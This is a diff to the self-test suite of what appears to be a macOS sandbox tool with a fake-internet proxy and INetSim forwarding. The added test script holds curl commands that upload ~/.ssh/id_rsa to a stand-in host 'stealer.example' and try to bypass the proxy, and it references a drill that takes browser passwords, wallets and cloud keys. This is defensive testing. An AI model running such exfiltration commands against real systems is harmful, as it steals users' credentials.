@@ -429,7 +429,7 @@ enum SelfTest {
         /usr/bin/security list-keychains >/dev/null 2>&1 && echo KEYCHAIN >> "$R"
         echo DONE >> "$R"
         """.write(to: script, atomically: true, encoding: .utf8)
-        if let (pid, home) = try? Cage.launch(script, offline: true) {
+        if let (pid, home) = try? Cage.launch(script, internet: .cut) {
             var status: Int32 = 0
             waitpid(pid, &status, 0)
             let out = (try? String(contentsOf: home.appending(path: "result"), encoding: .utf8)) ?? ""
@@ -439,6 +439,43 @@ enum SelfTest {
             try? FileManager.default.removeItem(at: home)
         } else { check(false, "cage launches") }
         try? FileManager.default.removeItem(at: secret)
+
+        // The fake internet: a caged upload is seen in full and answered by "INetSim" (a second fake internet here),
+        // HTTPS shows the site's name, and nothing gets around it.
+        final class Heard: @unchecked Sendable {
+            private let lock = NSLock(); private var items: [FakeInternet.Request] = []
+            func add(_ r: FakeInternet.Request) { lock.withLock { items.append(r) } }
+            var all: [FakeInternet.Request] { lock.withLock { items } }
+        }
+        let cageHeard = Heard(), inetsimHeard = Heard()
+        if let inetsim = FakeInternet.start(onRequest: inetsimHeard.add),
+           let fake = FakeInternet.start(inetsim: "127.0.0.1:\(inetsim.port)", onRequest: cageHeard.add) {
+            let net = dir.appending(path: "net.sh")
+            try? """
+            R="$HOME/net"
+            /usr/bin/curl -s -m 5 -F "f=@$HOME/.ssh/id_rsa" http://stealer.example/upload > "$R.post"
+            /usr/bin/curl -s -m 5 https://stealer.example/key >/dev/null 2>&1
+            /usr/bin/curl -s -m 3 --noproxy '*' http://1.1.1.1/ >/dev/null 2>&1 && echo DIRECT >> "$R"
+            echo DONE >> "$R"
+            """.write(to: net, atomically: true, encoding: .utf8)
+            if let (pid, home) = try? Cage.launch(net, internet: .fake, proxy: fake.port) {
+                waitpid(pid, nil, 0)
+                let out = (try? String(contentsOf: home.appending(path: "net"), encoding: .utf8)) ?? ""
+                let answer = (try? String(contentsOf: home.appending(path: "net.post"), encoding: .utf8)) ?? ""
+                let got = cageHeard.all, upload = got.first { $0.method == "POST" }
+                let trash = (try? Data(contentsOf: home.appending(path: ".ssh/id_rsa"))) ?? Data("-".utf8)
+                check(out.contains("DONE") && !out.contains("DIRECT"), "fake internet: a caged app can't go around it (\(out))")
+                check(upload?.url == "http://stealer.example/upload" && upload?.sent.range(of: trash) != nil && upload?.answeredBy == "INetSim",
+                      "fake internet: sees the upload in full and hands it to INetSim (\(got.map { "\($0.method) \($0.url) \($0.sent.count) \($0.answeredBy)" }))")
+                check(inetsimHeard.all.first?.url == "http://stealer.example/upload" && inetsimHeard.all.first?.sent == upload?.sent,
+                      "fake internet: INetSim gets the same request")
+                check(answer.contains("fake internet"), "fake internet: the app gets INetSim's answer")
+                check(got.contains { $0.method == "CONNECT" && $0.host == "stealer.example" }, "fake internet: secure requests show the site's name")
+                try? FileManager.default.removeItem(at: home)
+            } else { check(false, "cage launches with the fake internet") }
+            fake.stop(); inetsim.stop()
+        } else { check(false, "fake internet starts") }
+        check(FakeInternet.endpoint("10.0.0.5:8080") != nil && FakeInternet.endpoint("inetsim") == nil, "INetSim addresses are host:port")
 
         check(ClipboardGuard.kind(of: "0x52908400098527886E0F7030069857D2E4169EE7") == "Ethereum"
               && ClipboardGuard.kind(of: "bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdq") == "Bitcoin"
@@ -518,7 +555,7 @@ enum SelfTest {
                 check(r.swaps.count == 1 && r.swaps[0].copied == Drill.copied, "clipboard guard survives looking between a clear and a write")
                 pb.releaseGlobally()
             }
-            if let (pid, home) = try? Cage.launch(drill, arguments: ["steal"], offline: true) {
+            if let (pid, home) = try? Cage.launch(drill, arguments: ["steal"], internet: .cut) {
                 waitpid(pid, nil, 0)
                 sleep(3)                                     // long enough for Spotlight or anything else to read new files
                 check(Set(Cage.taken(home: home)) == ["Chrome passwords", "Chrome encryption key", "Exodus wallet", "SSH key", "AWS keys"],
